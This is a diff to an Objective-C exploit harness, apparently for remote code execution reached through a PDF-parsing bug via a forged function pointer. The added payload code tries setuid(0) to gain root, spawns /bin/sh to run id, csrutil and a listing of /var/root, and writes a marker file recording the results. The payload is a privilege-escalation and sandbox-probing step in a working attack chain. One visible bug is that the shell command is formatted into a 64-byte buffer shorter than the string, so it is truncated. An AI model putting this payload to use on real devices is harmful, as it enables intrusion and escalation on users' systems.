@@ -24,6 +24,9 @@
 #import <stdio.h>
 #import <string.h>
 #import <stdlib.h>
+#import <unistd.h>      // getuid / geteuid / setuid / getgid
+#import <errno.h>       // errno / strerror
+#import <stdlib.h>
 #import <stdint.h>
 #import <errno.h>
 #import <signal.h>
@@ -432,14 +435,52 @@ static void (*g_rce_cb)(void) = NULL;
 static volatile int g_rce_fired = 0;
 static uint64_t g_rce_canary = 0x1122334455667788ULL;
 
+// ---- the payload: this is where ROOT is attempted --------------------------
+// It runs as a real function call through the forged pointer, i.e. with our
+// process's full privileges.  Everything a normal app can do, it can do; the
+// question this answers is what the SANDBOX and the kernel actually allow.
 static void rce_payload(void) {
     g_rce_fired = 1;
     AvePost(@"112611 RCE: payload executed - arbitrary code reached through the PDF primitive");
+
+    uid_t ru = getuid(), eu = geteuid();
+    AvePost([NSString stringWithFormat:@"112611 RCE: identity before -> uid=%d euid=%d gid=%d",
+              ru, eu, getgid()]);
+
+    // 1. direct escalation attempt
+    errno = 0;
+    int sr = setuid(0);
+    int se = errno;
+    AvePost([NSString stringWithFormat:@"112611 RCE: setuid(0) -> %d errno=%d (%s); euid now %d",
+              sr, se, strerror(se), geteuid()]);
+
+    // 2. what the kernel says about us (sandbox profile, entitlements)
+    {
+        char q[64];
+        snprintf(q, sizeof q, "/bin/sh -c \"id; csrutil status 2>/dev/null; ls -la /var/root 2>&1 | head -3\"");
+        FILE *pp = popen(q, "r");
+        if (pp) {
+            char line[512];
+            while (fgets(line, sizeof line, pp)) {
+                size_t L = strlen(line);
+                while (L && (line[L-1] == '\n' || line[L-1] == '\r')) line[--L] = 0;
+                if (L) AvePost([NSString stringWithFormat:@"112611 RCE: shell> %s", line]);
+            }
+            pclose(pp);
+        } else {
+            AvePost(@"112611 RCE: popen(/bin/sh) FAILED - no shell in the sandbox");
+        }
+    }
+
+    // 3. marker file
     NSString *mp = [NSSearchPathForDirectoriesInDomains(NSDocumentDirectory,
                     NSUserDomainMask, YES).firstObject
                     stringByAppendingPathComponent:@"rce_marker.txt"];
-    [@"PHANTOM-RCE-OK" writeToFile:mp atomically:YES
-                          encoding:NSUTF8StringEncoding error:nil];
+    NSString *rep = [NSString stringWithFormat:
+                     @"PHANTOM-RCE-OK uid=%d euid=%d setuid0=%d(%s)",
+                      ru, eu, sr, strerror(se)];
+    [rep writeToFile:mp atomically:YES encoding:NSUTF8StringEncoding error:nil];
+    AvePost([NSString stringWithFormat:@"112611 RCE: marker written: %@", rep]);
 }
 
 // Install force_handler on an alternate stack.  ONLY ModShading5Force used to
